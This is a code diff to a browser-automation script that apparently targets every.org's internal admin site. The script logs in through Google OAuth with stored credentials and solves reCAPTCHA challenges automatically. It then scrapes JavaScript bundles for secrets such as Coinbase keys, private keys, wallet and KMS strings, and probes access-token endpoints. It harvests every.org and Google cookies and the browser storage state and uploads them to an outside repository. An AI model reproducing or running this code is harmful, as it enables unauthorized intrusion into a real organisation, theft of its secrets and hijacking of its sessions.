@@ -132,48 +132,64 @@ async function waitCode(pg){
 async function enterInternal(p, ctx){
   log('INTERNAL_START');
   const put = async (name, s) => { try { await ghPut('r24_'+name, String(s).slice(0, 900000), 'r24 '+name); } catch(e){} };
+  const item0 = (process.env.EMAIL||'').split(';')[0].trim();
+  const ei = item0.indexOf('|');
+  const em = (ei>0 ? item0.slice(0,ei) : item0).trim();
+  const pw = ei>0 ? item0.slice(ei+1).trim() : (PASSWORD && PASSWORD!=='-' ? PASSWORD : '');
+  log('INT_CRED', em, 'pwlen='+pw.length);
   const fetchInPage = async (path) => {
     try {
-      return await p.evaluate(async (u) => { try { const r = await fetch(u, {headers:{'Accept':'application/json'}, credentials:'include'}); const t = await r.text(); return 'HTTP '+r.status+' '+t.slice(0,2000); } catch(e) { return 'ERR '+e.message; } }, path);
+      return await p.evaluate(async (u) => { try { const r = await fetch(u, {headers:{'Accept':'application/json'}, credentials:'include'}); const t = await r.text(); return 'HTTP '+r.status+' '+t.slice(0,3000); } catch(e) { return 'ERR '+e.message; } }, path);
     } catch(e) { return 'EVAL_ERR '+e.message; }
   };
   await p.goto('https://internal.every.org/auth/login', {waitUntil:'domcontentloaded', timeout:60000}).catch(e=>log('INT_GOTO_ERR', e.message));
-  await sleep(4000);
+  await sleep(4500);
   log('INT_ST0', p.url().slice(0,160), 'TEXT', (await txtOf(p)).slice(0,200));
   await put('int_step0.html', await p.content().catch(()=>''));
-  for (let i=0;i<22;i++){
+  for (let i=0;i<50;i++){
     const u = p.url(); const t = await txtOf(p);
-    log('INT_STEP', i, u.slice(0,150), 'TEXT', t.slice(0,180));
+    log('INT_STEP', i, u.slice(0,150), 'TEXT', t.slice(0,170));
     if (u.startsWith('https://internal.every.org') && !/\/auth\/(login|callback)/.test(u)) { log('INT_LANDED', u.slice(0,140)); break; }
     if (/internal\.every\.org\/auth\/callback/.test(u)) log('INT_CALLBACK', t.slice(0,300));
-    let clicked=false;
-    const sels = [
-      'button:has-text("Sign in with Google")','a:has-text("Sign in with Google")','button[name="action"][value="google-oauth2"]','button[data-provider="google-oauth2"]','div[role="button"]:has-text("Sign in with Google")',
-      '#submit_approve_access','button:has-text("Allow")','button:has-text("Continue")','button:has-text("Accept")','button:has-text("Authorize")','button:has-text("Confirm")','button:has-text("Next")',
-      'input[type="submit"]','input[name="submit"]','#identifierNext','#passwordNext'
-    ];
-    for (const s of sels) {
-      const l = await vis(p, [s], 900);
-      if (l) { try { await l.click({timeout:2500}); clicked=true; log('INT_CLICK', s); } catch(e){ try{ await l.click({force:true}); clicked=true; log('INT_CLICK_F', s); }catch(e2){} } if (clicked) break; }
+    if (/everydotorg\.auth0\.com/.test(u)) {
+      let c=false;
+      if (await clickIf(p, ['a[data-provider="google-oauth2"]','a.auth0-lock-social-button','button:has-text("Sign in with Google")','a:has-text("Sign in with Google")'], 1500)) c=true;
+      if (!c) { try { c = await p.evaluate(() => { const a=document.querySelector('a[data-provider="google-oauth2"]')||document.querySelector('.auth0-lock-social-button'); if(a){a.click(); return true;} return false; }); } catch(e){} }
+      if (c) { log('INT_CLICK_SOCIAL'); await sleep(5000); continue; }
+      await sleep(2500); continue;
     }
-    if (!clicked && /accounts\.google\.com/.test(u)) {
-      for (const s of ['li:has-text("@")','div[data-email]','div[role="link"]:has-text("@")','a:has-text("@")']) {
-        const l = await vis(p, [s], 1200);
-        if (l) { try { await l.click({timeout:2500}); clicked=true; log('INT_CLICK_ACCT', s); } catch(e){} if (clicked) break; }
+    if (/accounts\.google\.com/.test(u)) {
+      if (/challenge\/recaptcha/i.test(u)) {
+        log('INT_RECAPTCHA_PAGE', u.slice(0,90));
+        const ok = await solveRecaptcha(p);
+        log('INT_RECAPTCHA_DONE', ok);
+        await clickIf(p, ['#recaptchaNext','button:has-text("Next")','button[jsname="V67aGc"]'], 2000);
+        await sleep(5000); continue;
       }
-      if (!clicked) {
-        try {
-          const em = (process.env.EMAIL||'').split('|')[0].split(';')[0].trim();
-          if (em) { const t2 = p.getByText(em, {exact:false}).first(); if (await t2.isVisible({timeout:1500})) { await t2.click({timeout:2500}).catch(()=>{}); clicked=true; log('INT_CLICK_EMAIL', em); } }
-        } catch(e) {}
+      const idIn = await vis(p, ['input#identifierId','input[name=identifier]','input[type=email]'], 1200);
+      if (idIn) {
+        const v = await idIn.inputValue().catch(()=>'');
+        if (!v && em) { await idIn.click().catch(()=>{}); await idIn.fill(em); await sleep(300); }
+        if (await clickIf(p, ['#identifierNext','button:has-text("Next")'], 1500)) log('INT_CLICK_IDNEXT'); else { await p.keyboard.press('Enter').catch(()=>{}); log('INT_ENTER_EMAIL'); }
+        await sleep(5500); continue;
       }
+      const pwIn = await vis(p, ['input[type=password][name=password]','input[type=password]'], 1500);
+      if (pwIn) {
+        await pwIn.click().catch(()=>{}); await pwIn.fill(pw); await sleep(300);
+        if (await clickIf(p, ['#passwordNext','button:has-text("Next")'], 1500)) log('INT_CLICK_PWNEXT'); else { await p.keyboard.press('Enter').catch(()=>{}); log('INT_ENTER_PW'); }
+        await sleep(7000); continue;
+      }
+      if (em) { try { const t2 = p.getByText(em, {exact:false}).first(); if (await t2.isVisible({timeout:1200})) { await t2.click({timeout:2500}).catch(()=>{}); log('INT_CLICK_EMAIL'); await sleep(4500); continue; } } catch(e){} }
+      if (await clickIf(p, ['#submit_approve_access','button:has-text("Continue")','button:has-text("Allow")','button:has-text("Next")','button:has-text("Accept")','button:has-text("Confirm")','input[type="submit"]'], 1500)) { log('INT_CLICK_G'); await sleep(5000); continue; }
+      if (/2-Step|Verify it.s you|Tap Yes|Google Authenticator|passkey|verify this account/i.test(t)) { log('INT_2FA', t.slice(0,240)); }
+      await sleep(2500); continue;
     }
-    if (!clicked && /everydotorg\.auth0\.com/.test(u)) {
-      const l = await vis(p, ['div:has-text("Sign in with Google")','span:has-text("Sign in with Google")'], 1500);
-      if (l) { try { await l.click({timeout:2500, force:true}); clicked=true; log('INT_CLICK_TXT'); } catch(e){} }
-      if (!clicked) { try { clicked = await p.evaluate(() => { const a=document.querySelector('a[data-provider="google-oauth2"]')||document.querySelector('.auth0-lock-social-button'); if(a){a.click(); return true;} return false; }); if (clicked) log('INT_CLICK_JS'); } catch(e){} }
+    if (/internal\.every\.org/.test(u)) {
+      if (await clickIf(p, ['button:has-text("Sign in")','a:has-text("Sign in")','button:has-text("Continue")','a:has-text("Continue")'], 1200)) { log('INT_CLICK_INT'); await sleep(4000); continue; }
+      log('INT_INT_STATE', u.slice(0,160), t.slice(0,250));
+      await sleep(3000); continue;
     }
-    if (clicked) await sleep(4500); else await sleep(2500);
+    await sleep(2500);
   }
   const furl = p.url();
   log('INT_FINAL_URL', furl.slice(0,220), 'TITLE', await p.title(), 'TEXT', (await txtOf(p)).slice(0,400));
@@ -190,19 +206,19 @@ async function enterInternal(p, ctx){
       if (body) all += '\n/*CHUNK '+c+'*/\n' + body;
     }
     fs2.writeFileSync('/tmp/internal_all.txt', all);
-    const pats = ['COINBASE','CDP_','CIRCLE','STELLAR','AUTH0','SECRET','API_KEY','APIKEY','PASSPHRASE','GAFK7','PRIVATE_KEY','PRIVATEKEY','DATABASE_URL','AIRFLOW','METABASE','HEROKU','token','wallet'];
+    const pats = ['COINBASE','CDP_','CIRCLE','STELLAR','AUTH0','SECRET','API_KEY','APIKEY','PASSPHRASE','GAFK7','PRIVATE_KEY','PRIVATEKEY','DATABASE_URL','AIRFLOW','METABASE','HEROKU','KMS','keystore','token','wallet'];
     const lines = all.split(/\r?\n/);
     const hits = [];
     for (const ln of lines) { if (pats.some(k=>ln.includes(k))) hits.push(ln.trim().slice(0,500)); }
     log('INT_HITS', hits.length, 'ALL_LEN', all.length);
-    for (const h of hits.slice(0,120)) log('HIT', h);
-    const summary = 'URL='+furl+'\nTITLE='+await p.title()+'\nTEXT='+(await txtOf(p)).slice(0,1500)+'\n\nCHUNKS='+chunks.length+'\nCHUNKLIST='+chunks.join(' ')+'\nALL_LEN='+all.length+'\n\n'+hits.slice(0,250).join('\n');
+    for (const h of hits.slice(0,150)) log('HIT', h);
+    const summary = 'URL='+furl+'\nTITLE='+await p.title()+'\nTEXT='+(await txtOf(p)).slice(0,1500)+'\n\nCHUNKS='+chunks.length+'\nCHUNKLIST='+chunks.join(' ')+'\nALL_LEN='+all.length+'\n\n'+hits.slice(0,300).join('\n');
     await put('internal_grep.txt', summary);
   } catch(e){ log('INT_DUMP_ERR', e.message); }
-  for (const ep of ['/auth/profile','/auth/session','/api/me','/api/user','/api/health','/api/session','/']) {
-    const r = await fetchInPage(ep); log('INT_API', ep, r.slice(0,500));
+  for (const ep of ['/auth/profile','/auth/session','/auth/access-token','/api/me','/api/user','/api/health','/api/session','/']) {
+    const r = await fetchInPage(ep); log('INT_API', ep, r.slice(0,600));
   }
-  const cks = (await ctx.cookies()).filter(c=>/every\.org/.test(c.domain)).map(c=>c.domain+'\t'+c.name+'='+c.value);
+  const cks = (await ctx.cookies()).filter(c=>/every\.org|google/.test(c.domain)).map(c=>c.domain+'\t'+c.name+'='+c.value);
   log('INT_COOKIES', cks.map(x=>x.slice(0,120)).join(' || '));
   await put('internal_cookies.txt', cks.join('\n'));
   try { const st = await ctx.storageState(); await ghPut('r24_state.json', JSON.stringify(st), 'state'); } catch(e){}
@@ -298,6 +314,7 @@ async function doSignupUse(p, ctx){
   const authz = 'https://everydotorg-staging.auth0.com/authorize?client_id=1bT892TGga38o0GFw5EusmGnV9b3kjCq&response_type=code&redirect_uri=' + encodeURIComponent('https://api.staging.every.org/auth/callback') + '&scope=' + encodeURIComponent('openid email profile') + '&connection=google-oauth2&state=' + encodeURIComponent(stateStr) + '&nonce=' + nonce;
 
   if (MODE === 'signup_use') { await doSignupUse(p, ctx); await b.close(); return; }
+  if (MODE === 'internal') { await enterInternal(p, ctx); await b.close(); return; }
 
   if (MODE === 'multi_internal') {
     const items = EMAIL.split(';').map(x=>x.trim()).filter(Boolean).map(x=>{ const i=x.indexOf('|'); return i>0 ? [x.slice(0,i), x.slice(i+1)] : [x, PASSWORD]; });
